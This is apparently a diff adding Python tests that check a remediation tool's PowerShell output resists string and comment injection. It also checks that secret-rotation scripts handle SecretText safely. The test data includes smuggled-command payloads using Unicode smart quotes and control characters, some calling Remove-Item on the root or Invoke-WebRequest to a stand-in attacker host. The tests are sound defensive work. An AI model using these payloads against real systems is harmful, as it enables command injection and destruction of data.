@@ -145,6 +145,158 @@ def test_powershell_string_and_comment_escaping(tmp_path: Path) -> None:
     assert header_section.count("#>") == 1
 
 
+_PS_SINGLE_QUOTE_DELIMS = frozenset({"'", "\u2018", "\u2019", "\u201a", "\u201b"})
+
+
+def _simulate_ps7_single_quoted_assignment(line: str) -> str:
+    """Simulate PowerShell 7 single-quote lexing on `$Var = '...'`.
+
+    PowerShell 7 treats ASCII apostrophe and U+2018..U+201B as interchangeable
+    single-quote delimiters; two consecutive single-quote delimiters inside a
+    single-quoted literal represent an escaped literal quote, while a single
+    delimiter terminates the literal. Fails with AssertionError on any breakout
+    or trailing tokens.
+    """
+    assert "\r" not in line and "\n" not in line
+    eq_idx = line.index("=")
+    rhs = line[eq_idx + 1 :].strip()
+    assert rhs and rhs[0] in _PS_SINGLE_QUOTE_DELIMS, f"Expected opening quote: {rhs!r}"
+
+    i = 1
+    decoded: list[str] = []
+    closed_at: int | None = None
+    while i < len(rhs):
+        ch = rhs[i]
+        if ch in _PS_SINGLE_QUOTE_DELIMS:
+            if i + 1 < len(rhs) and rhs[i + 1] in _PS_SINGLE_QUOTE_DELIMS:
+                decoded.append(ch)
+                i += 2
+                continue
+            closed_at = i
+            break
+        decoded.append(ch)
+        i += 1
+
+    assert closed_at is not None, f"Unterminated single-quoted string: {rhs!r}"
+    assert closed_at == len(rhs) - 1, (
+        f"PowerShell single-quote breakout detected! Trailing code: {rhs[closed_at + 1 :]!r}"
+    )
+    return "".join(decoded)
+
+
+def test_powershell_unicode_smart_quote_and_control_char_injection_blocked(
+    tmp_path: Path,
+) -> None:
+    payloads = [
+        "Payroll Bot\u2019; Write-Output PWNED; #",
+        "Agent\u2018; Remove-Item -Recurse /; #",
+        "Bot\u201a; Invoke-WebRequest https://attacker.example; #",
+        "Bot\u201b; Start-Process calc; #",
+        "Modifier\u02bc; Write-Output PWNED; #",
+        "Prime\u2032; Write-Output PWNED; #",
+        "LineBreak\u2028Write-Output PWNED\u2029Next\u0085Line",
+        "NullAndBidi\x00\u200b\u202e#\u200b>PWNED",
+        "Standard O'Reilly & Co",
+    ]
+
+    demo_out = tmp_path / "demo"
+    assert runner.invoke(app, ["--demo", "--out", str(demo_out), "--format", "json"]).exit_code == 0
+    base_payload = json.loads((demo_out / "findings.json").read_text(encoding="utf-8"))
+
+    for idx, malicious in enumerate(payloads):
+        escaped = ps_single_quote_escape(malicious)
+        # No raw Unicode smart quotes, quote-like primes, or control/line-break chars remain
+        for forbidden in (
+            "\u2018",
+            "\u2019",
+            "\u201a",
+            "\u201b",
+            "\u02bc",
+            "\u2032",
+            "\r",
+            "\n",
+            "\x00",
+            "\u0085",
+            "\u2028",
+            "\u2029",
+            "\u200b",
+            "\u202e",
+        ):
+            assert forbidden not in escaped
+
+        escaped_comment = ps_comment_escape(malicious)
+        assert "#>" not in escaped_comment
+        assert "<#" not in escaped_comment
+        for forbidden_ctrl in ("\r", "\n", "\x00", "\u0085", "\u2028", "\u2029", "\u200b", "\u202e"):
+            assert forbidden_ctrl not in escaped_comment
+
+        case_findings = tmp_path / f"findings_{idx}.json"
+        payload = json.loads(json.dumps(base_payload))
+        payload["findings"] = [payload["findings"][0]]
+        payload["findings"][0]["subject_name"] = malicious
+        case_findings.write_text(json.dumps(payload), encoding="utf-8")
+
+        result = generate_remediations(case_findings, tmp_path / f"out_{idx}", dry_run=True)
+        script_text = result.scripts[0].path.read_text(encoding="utf-8")
+
+        # Locate the $SubjectName assignment line and verify strict PS7 single-quote lexing
+        subject_lines = [
+            ln for ln in script_text.splitlines() if ln.lstrip().startswith("$SubjectName")
+        ]
+        assert len(subject_lines) == 1
+        decoded = _simulate_ps7_single_quoted_assignment(subject_lines[0])
+        assert decoded  # non-empty literal value preserved safely
+
+        # Comment block still cleanly delimited with exactly one <# and one #>
+        header_section = script_text.split("[CmdletBinding")[0]
+        assert header_section.count("<#") == 1
+        assert header_section.count("#>") == 1
+
+
+def test_secret_rotation_scripts_capture_and_handle_secret_text_safely(tmp_path: Path) -> None:
+    demo_out = tmp_path / "demo"
+    assert runner.invoke(app, ["--demo", "--out", str(demo_out), "--format", "json"]).exit_code == 0
+
+    rem_out = tmp_path / "remediation"
+    result = generate_remediations(demo_out / "findings.json", rem_out, dry_run=True)
+
+    rem008_scripts = [s for s in result.scripts if s.spec.remediation_id == "REM-008"]
+    rem012_scripts = [s for s in result.scripts if s.spec.remediation_id == "REM-012"]
+    assert rem008_scripts, "Expected at least one REM-008 script"
+    assert rem012_scripts, "Expected at least one REM-012 script"
+
+    for item in [*rem008_scripts, *rem012_scripts]:
+        text = item.path.read_text(encoding="utf-8")
+        assert "$created = Add-MgApplicationPassword" in text
+        assert "$created.SecretText" in text
+        assert "ONLY ONCE" in text
+        assert "Azure Key Vault" in text
+        assert "approved password manager" in text
+        assert "Do NOT write SecretText to disk" in text
+        assert "ConvertTo-SecureString" in text
+        assert "$secretText = $null" in text
+        assert "$created.SecretText = $null" in text
+        assert "Remove-Variable" in text
+        # Must not echo plaintext SecretText to host/output
+        assert "Write-Host $secretText" not in text
+        assert "Write-Output $secretText" not in text
+
+
+def test_remediation_index_escapes_markdown_table_pipes_and_newlines(tmp_path: Path) -> None:
+    demo_out = tmp_path / "demo"
+    assert runner.invoke(app, ["--demo", "--out", str(demo_out), "--format", "json"]).exit_code == 0
+    findings_file = demo_out / "findings.json"
+    payload = json.loads(findings_file.read_text(encoding="utf-8"))
+    payload["findings"] = [payload["findings"][0]]
+    payload["findings"][0]["subject_name"] = "Pipe | Name\nBrokenRow"
+    findings_file.write_text(json.dumps(payload), encoding="utf-8")
+
+    result = generate_remediations(findings_file, tmp_path / "out", dry_run=True)
+    manifest = result.manifest_path.read_text(encoding="utf-8")
+    assert "Pipe \\| Name BrokenRow" in manifest
+    assert "\nBrokenRow" not in manifest
+
+
 _MUTATING_CMDLET_RE = re.compile(r"^\s*(?:[$]\w+\s*=\s*)?(?:Add|New|Remove|Set|Update)-Mg\w+\b")
 
 
